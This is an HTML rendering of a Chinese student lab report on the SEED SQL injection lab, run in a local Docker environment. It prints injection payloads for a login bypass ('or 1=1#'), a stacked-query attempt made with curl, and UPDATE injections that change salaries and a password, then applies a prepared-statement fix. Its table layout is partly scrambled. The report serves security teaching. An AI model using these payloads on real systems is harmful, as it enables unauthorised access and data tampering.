@@ -1,0 +1,359 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex, nofollow">
+  <title>SQL 注入 · 实验报告</title>
+  <link rel="stylesheet" href="../assets/report.css">
+</head>
+<body>
+  <header class="report-head">
+    <div class="report-kicker">实验报告原文</div>
+    <h1>SQL 注入</h1>
+    
+  </header>
+  <article class="report-doc">
+    <p>﻿课程实践报告</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>课 程</th>
+<th>网络攻防技术(314006040)</th>
+<th></th>
+<th></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>课 序 号</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>2</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>作业名称</td>
+<td></td>
+<td>SQL 注入实验</td>
+<td></td>
+</tr>
+<tr>
+<td>----</td>
+<td>---</td>
+<td>--------</td>
+<td>---</td>
+</tr>
+<tr>
+<td>评 分</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>姓 名</td>
+<td>（已隐去）</td>
+<td>学号</td>
+<td>（已隐去）</td>
+</tr>
+<tr>
+<td>---</td>
+<td>---</td>
+<td>---</td>
+<td>-------------</td>
+</tr>
+<tr>
+<td>评阅意见</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+</tbody>
+</table></div>
+<p>网络攻防技术(314006040)
+1 作业题目
+利用程序中的漏洞来做 注入攻击，同时学习防御此类攻击的技术
+SQL
+2 实验环境与测试端口构造方法
+实验环境
+的 Ubuntu 20.04 VM
+实验步骤
+一、实验准备</p>
+<ol>
+<li>导入docker</li>
+<li>启动实验环境</li>
+</ol>
+<p>网络攻防技术(314006040)
+3. 验证网站
+二、任务2.1</p>
+<ol>
+<li>首先确认两个容器都在运行：</li>
+<li>进入网站并在登录页输入：
+Username：admin' or 1=1#
+Password：x</li>
+<li>得到员工信息：
+三、任务2.2</li>
+</ol>
+<p>网络攻防技术(314006040)</p>
+<ol>
+<li>执行</li>
+<li>查看结果
+四、任务2.3
+| 1. 执行curl        | -G 'http://www.seed-server.com/unsafe_home.php' |                   |             | \   |
+| ---------------- | ----------------------------------------------- | ----------------- | ----------- | --- |
+| --data-urlencode |                                                 | &quot;username=admin'; | SELECT 1;#&quot; | \   |
+| --data-urlencode |                                                 | &quot;Password=x&quot;      |             |     |</li>
+<li>结果如下</li>
+</ol>
+<p>网络攻防技术(314006040)
+可以看出不会像前面一样显示全部员工信息</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>3. 执 行</th>
+<th>查 看 原</th>
+<th>因</th>
+<th></th>
+<th></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td></td>
+<td></td>
+<td>docker-compose</td>
+<td>exec www</td>
+<td>grep -nE</td>
+</tr>
+<tr>
+<td>'query</td>
+<td>multi_query'</td>
+<td>/var/www/SQL_Injection/unsafe_home.php</td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>这里使用的是单条语句接口，而不是允许多条语句的</td>
+<td></td>
+<td></td>
+<td>multi_query()</td>
+<td></td>
+</tr>
+<tr>
+<td>五、任务3.1</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>1. 选择修改文件并输入',</td>
+<td></td>
+<td>salary=999999</td>
+<td>WHERE name='Alice';#</td>
+<td></td>
+</tr>
+<tr>
+<td>--------------</td>
+<td>---</td>
+<td>-------------</td>
+<td>--------------------</td>
+<td>---</td>
+</tr>
+</tbody>
+</table></div>
+<ol start="2">
+<li>工资变为999999</li>
+</ol>
+<p>网络攻防技术(314006040)
+六、任务3.2：修改他人工资</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>同样在nickname</th>
+<th>中输入', salary=1</th>
+<th>WHERE name='Boby';#</th>
+<th></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>七、任务3.3</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>在nickname</td>
+<td>输入', Password=SHA1('boby123')</td>
+<td></td>
+<td>WHERE name='Boby';#</td>
+</tr>
+<tr>
+<td>---------</td>
+<td>-----------------------------</td>
+<td>---</td>
+<td>-------------------</td>
+</tr>
+<tr>
+<td>之后登录Boby，密码boby123</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+</tbody>
+</table></div>
+<p>网络攻防技术(314006040)
+八、任务4
+修改漏洞代码
+重新启动</p>
+<p>网络攻防技术(314006040)
+打开防御页面，注入失败
+正常登陆成功</p>
+<p>网络攻防技术(314006040)
+实验总结
+3
+有趣观察与感受</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>我最直观的观察是，SQL</th>
+<th></th>
+<th>注入并不需要破解密码，而是通过改变原</th>
+<th></th>
+<th></th>
+<th>SQL 语</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>句的逻辑来绕过身份验证。例如输入</td>
+<td></td>
+<td></td>
+<td><code>' or 1=1#</code></td>
+<td>后，密码条件被</td>
+<td><code>#</code> 注释，查</td>
+</tr>
+<tr>
+<td>询条件始终成立，因此可以直接登录。这个过程说明，用户输入如果直接拼接到</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>SQL 语句中，普通字符串就可能改变程序的执行逻辑。但这个部分其实之前实训</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>也做过两三次了，所以我并没有很多新的收获</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>后续任务中，经过</td>
+<td></td>
+<td>curl 重复实验，我收货到</td>
+<td></td>
+<td>SQL 注入其实与浏览器无关，</td>
+<td></td>
+</tr>
+<tr>
+<td>--------</td>
+<td>----------</td>
+<td>--------------</td>
+<td>-----------------</td>
+<td>---------------</td>
+<td>--------</td>
+</tr>
+<tr>
+<td>本质上是对</td>
+<td>HTTP 参数和后端</td>
+<td>SQL</td>
+<td>拼接过程的利用。UPDATE注入比</td>
+<td></td>
+<td>SELECT 注</td>
+</tr>
+<tr>
+<td>入危害更大，因为它不仅能读取数据，还能修改工资和密码，说明注入漏洞的影</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>响取决于数据库操作类型。</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>实验中，附加第二条</td>
+<td></td>
+<td>SQL 语句时出现了语法错误，这说明数据库接口和配</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>-----------------------------</td>
+<td>---</td>
+<td>-------------------------</td>
+<td>---------------</td>
+<td>---------------</td>
+<td>---</td>
+</tr>
+<tr>
+<td>置可能限制多语句执行，但这并不能解决基本的</td>
+<td></td>
+<td></td>
+<td></td>
+<td>SQL 注入问题。真正有效的防</td>
+<td></td>
+</tr>
+<tr>
+<td>御方法是使用PreparedStatement。它将SQL</td>
+<td></td>
+<td></td>
+<td>结构和用户数据分开，即使输入中</td>
+<td></td>
+<td></td>
+</tr>
+<tr>
+<td>包含SQL关键字，也只会被当作普通数据处理。</td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+</tbody>
+</table></div>
+<p>网络攻防技术(314006040)
+心得体会
+通过本实验，我认识到安全问题往往来自很小的代码习惯。Prepared
+Statement、输入验证和最小权限原则虽然实现简单，但对防止 SQL 注入非常重
+要。实验也让我体会到，测试漏洞时应只在授权的实验环境中进行，如果自行地
+对官方网站进行注入操作，可能是违法行为，是受到法律约束的。在SQL 注入攻
+击的同时，我也更能体会到防御的重要性，否则热和一个看似很小的操作也会造
+成很大的损失。</p>
+
+  </article>
+</body>
+</html>
